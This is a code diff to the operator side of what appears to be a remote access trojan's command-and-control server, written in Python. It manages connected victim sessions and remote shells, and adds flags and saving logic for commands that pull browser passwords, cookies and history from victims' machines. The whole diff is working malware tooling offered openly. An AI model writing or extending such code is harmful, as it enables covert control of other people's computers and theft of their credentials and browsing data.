@@ -13,6 +13,7 @@ import questionary
 from werkzeug.utils import secure_filename
 
 from ..core.logger import log
+from ..utils.browser_args import BrowserCommandOptions, parse_browser_command
 from ..utils.commands import ALL_COMMAND_GROUPS, CommandID
 from ..utils.prompts import checkbox_prompt, confirm_prompt, select_prompt, text_prompt
 
@@ -96,6 +97,7 @@ async def handle_server_only(
             return True
 
     elif lc == CommandID.SESSIONS:
+        server.prune_dead_sessions()
         if not server.clients:
             log("No active clients connected.", severity="warning")
             return True
@@ -109,6 +111,7 @@ async def handle_server_only(
         return True
 
     elif lc.startswith(CommandID.SESSION):
+        server.prune_dead_sessions()
         sid = command[len(CommandID.SESSION) + 1 :].strip()
         if not sid:
             if not server.clients:
@@ -142,6 +145,7 @@ async def handle_server_only(
         target_sid = parts[1].strip() if len(parts) > 1 else None
 
         if base_cmd == CommandID.KILL:
+            server.prune_dead_sessions()
             if not target_sid:
                 if not server.clients:
                     log("No active clients connected.", severity="warning")
@@ -204,9 +208,7 @@ async def handle_server_only(
                 server.send_json(
                     ctx["socket"], {"type": "command", "content": "close_signal"}
                 )
-                server.close(ctx["socket"])
-            server.clients.clear()
-            server.socket.close()
+            server.shutdown()
             raise SystemExit(0)
 
     elif lc.startswith(CommandID.ECHO):
@@ -245,18 +247,36 @@ async def handle_client_specific(
     lc = command.lower()
 
     if lc in (CommandID.PWD, CommandID.CD):
-        server.send_json(client, {"type": "command", "content": CommandID.PWD})
+        if not server.send_json(client, {"type": "command", "content": CommandID.PWD}):
+            server.drop_session(client)
+            return True
         response = server.read_json(client)
-        msg = server.print_response(response)
-        if msg:
-            server._current_dir = msg  # type: ignore
+        if not response:
+            server.drop_session(client)
+            return True
+        msg = server.print_response(response, show_output=(lc == CommandID.PWD))
+        if (
+            msg
+            and server.active_session_id
+            and server.active_session_id in server.clients
+        ):
+            server.clients[server.active_session_id]["pwd"] = msg.strip()
 
     elif lc.startswith(CommandID.CD + " "):
-        server.send_json(client, {"type": "command", "content": command})
+        if not server.send_json(client, {"type": "command", "content": command}):
+            server.drop_session(client)
+            return True
         response = server.read_json(client)
+        if not response:
+            server.drop_session(client)
+            return True
         msg = server.print_response(response, show_output=False)
-        if msg:
-            server._current_dir = msg  # type: ignore
+        if (
+            msg
+            and server.active_session_id
+            and server.active_session_id in server.clients
+        ):
+            server.clients[server.active_session_id]["pwd"] = msg.strip()
 
     return None
 
@@ -266,13 +286,17 @@ async def _save_browser_data(
     client: socket.socket,
     command: str,
     data_type: str,
+    output_path: Optional[str] = None,
 ) -> Optional[bool]:
     """Internal helper to fetch and save browser data."""
-    server.send_json(client, {"type": "command", "content": command})
+    if not server.send_json(client, {"type": "command", "content": command}):
+        server.drop_session(client)
+        return True
     response = server.read_json(client)
 
     if not response:
-        return None
+        server.drop_session(client)
+        return True
 
     content = str(response.get("content", ""))
     status = response.get("status", "success")
@@ -283,10 +307,15 @@ async def _save_browser_data(
 
     # Saving logic
     default_filename = f"browser_{data_type}.json"
-    user_path = await text_prompt(
-        f"Where do you want to save the {data_type}?", default=default_filename
-    )
-    user_path = user_path.strip()
+    if output_path is not None:
+        user_path = output_path.strip()
+    else:
+        user_path = (
+            await text_prompt(
+                f"Where do you want to save the {data_type}?", default=default_filename
+            )
+        ).strip()
+
     if not user_path:
         return True
 
@@ -294,20 +323,24 @@ async def _save_browser_data(
     directory = path.parent
     filename = path.name
 
+    safe_filename = secure_filename(filename)
+    if not safe_filename:
+        log(f"Invalid output filename: '{user_path}'", severity="error")
+        return True
+
     if directory:
         directory.mkdir(parents=True, exist_ok=True)
 
-    safe_filename = secure_filename(filename)
     full_path = directory / safe_filename
 
-    if full_path.exists():
+    if output_path is None and full_path.exists():
         if not await confirm_prompt(
             f"The file {full_path} already exists. Do you want to overwrite?",
             default=False,
         ):
             return True
 
-    with open(full_path, "w") as file:
+    with open(full_path, "w", encoding="utf-8") as file:
         try:
             parsed_content = json.loads(content)
             json.dump(parsed_content, file, indent=4)
@@ -321,6 +354,7 @@ async def _save_browser_data(
 async def handle_browser_data(
     server: "Server",
     client: socket.socket,
+    options: Optional[BrowserCommandOptions] = None,
 ) -> Optional[bool]:
     """Interactively select what browser data to fetch."""
     choices = [
@@ -342,7 +376,18 @@ async def handle_browser_data(
         "all": CommandID.GET_BROWSER_ALL,
     }
 
-    return await _save_browser_data(server, client, command_map[selected], selected)
+    target_cmd = (
+        options.to_client_command(override_base=command_map[selected])
+        if options
+        else str(command_map[selected].value)
+    )
+    return await _save_browser_data(
+        server,
+        client,
+        target_cmd,
+        selected,
+        output_path=options.output if options else None,
+    )
 
 
 async def handle_app_specific(
@@ -350,34 +395,41 @@ async def handle_app_specific(
     client: socket.socket,
     command: str,
 ) -> Optional[bool]:
-    if command == CommandID.GET_BROWSER_DATA:
-        return await handle_browser_data(server, client)
+    browser_commands = {
+        CommandID.GET_BROWSER_DATA.value: None,
+        CommandID.GET_PASSWORDS.value: "passwords",
+        CommandID.GET_HISTORY.value: "history",
+        CommandID.GET_COOKIES.value: "cookies",
+        CommandID.GET_BROWSER_ALL.value: "all",
+    }
 
-    if command == CommandID.GET_PASSWORDS:
+    cmd_base = command.strip().split(" ", 1)[0]
+    if cmd_base in browser_commands:
+        try:
+            options = parse_browser_command(command)
+        except ValueError as e:
+            log(f"Invalid command flags: {e}", severity="error")
+            return True
+
+        data_type = browser_commands[cmd_base]
+        if data_type is None:
+            return await handle_browser_data(server, client, options)
         return await _save_browser_data(
-            server, client, CommandID.GET_PASSWORDS, "passwords"
+            server,
+            client,
+            options.to_client_command(),
+            data_type,
+            output_path=options.output,
         )
 
-    if command == CommandID.GET_HISTORY:
-        return await _save_browser_data(
-            server, client, CommandID.GET_HISTORY, "history"
-        )
-
-    if command == CommandID.GET_COOKIES:
-        return await _save_browser_data(
-            server, client, CommandID.GET_COOKIES, "cookies"
-        )
-
-    if command == CommandID.GET_BROWSER_ALL:
-        return await _save_browser_data(
-            server, client, CommandID.GET_BROWSER_ALL, "all"
-        )
-
-    server.send_json(client, {"type": "command", "content": command})
+    if not server.send_json(client, {"type": "command", "content": command}):
+        server.drop_session(client)
+        return True
     response = server.read_json(client)
 
     if not response:
-        return None
+        server.drop_session(client)
+        return True
 
     content = str(response.get("content", ""))
 
@@ -498,6 +550,7 @@ def handle_pty_session(
             packet = server.read_json(client)
             if not packet:
                 stop_event.set()
+                server.drop_session(client)
                 break
 
             pkt_type = packet.get("type", "")
@@ -539,11 +592,14 @@ def handle_other(
     command: str,
 ) -> Optional[bool]:
     """Fallback for unknown commands."""
-    server.send_json(client, {"type": "command", "content": command})
+    if not server.send_json(client, {"type": "command", "content": command}):
+        server.drop_session(client)
+        return True
     response = server.read_json(client)
 
     if not response:
-        return None
+        server.drop_session(client)
+        return True
 
     server.print_response(response, show_output=True)
     return True
